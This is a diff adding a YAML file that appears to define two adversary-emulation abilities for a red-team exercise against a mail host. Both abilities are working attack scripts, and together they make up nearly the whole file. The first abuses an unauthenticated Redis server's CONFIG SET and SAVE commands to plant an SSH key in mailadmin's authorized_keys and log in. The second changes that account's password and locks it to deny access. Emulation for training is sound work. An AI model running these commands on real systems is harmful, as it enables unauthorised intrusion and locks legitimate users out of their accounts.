@@ -1,0 +1,44 @@
+---
+- id: d4e5f6a7-8b9c-0d1e-2f3a-4b5c6d7e8f90
+  name: Write SSH key through unauthenticated Redis
+  description: >
+    Connects to Redis on mail (10.0.10.20:6379) with no AUTH, uses the
+    CONFIG SET dir/dbfilename + SAVE trick to write an SSH public key into
+    /home/mailadmin/.ssh/authorized_keys, then SSHes into mail as mailadmin
+    with the planted key.
+  tactic: initial-access
+  technique:
+    attack_id: T1098
+    name: "Account Manipulation: SSH authorized_keys via Redis"
+  platforms:
+    linux:
+      sh:
+        command: |
+          # The key lives in the red packet; Redis needs no password.
+          KEY=$(cat /opt/caldera/red-packet/redis_key.pub 2>/dev/null || echo "")
+          redis-cli -h 10.0.10.20 ping >/dev/null 2>&1 || { echo "redis door closed"; exit 1; }
+          redis-cli -h 10.0.10.20 config set dir /home/mailadmin/.ssh >/dev/null
+          redis-cli -h 10.0.10.20 config set dbfilename authorized_keys >/dev/null
+          printf '\n%s\n' "$KEY" | redis-cli -h 10.0.10.20 -x set k >/dev/null
+          redis-cli -h 10.0.10.20 save >/dev/null
+          ssh -o BatchMode=yes -o StrictHostKeyChecking=no mailadmin@10.0.10.20 'echo agent-up'
+  timeout: 60
+- id: e5f6a7b8-9c0d-1e2f-3a4b-5c6d7e8f9012
+  name: Lock out mailadmin
+  description: >
+    The hit: as mailadmin (via the planted key), change the account password
+    to a value only Red knows and disable the account, so Blue loses mail
+    login until Help Desk issues recovery tickets.
+  tactic: impact
+  technique:
+    attack_id: T1531
+    name: "Account Access Removal"
+  platforms:
+    linux:
+      sh:
+        command: |
+          PW="Red$(tr -dc a-z0-9 < /dev/urandom | head -c 8)"
+          ssh -o BatchMode=yes -o StrictHostKeyChecking=no mailadmin@10.0.10.20 \
+            "echo \"mailadmin:$PW\" | sudo chpasswd && sudo usermod -L mailadmin"
+          echo "lockout done: mailadmin password changed to $PW, account disabled"
+  timeout: 60
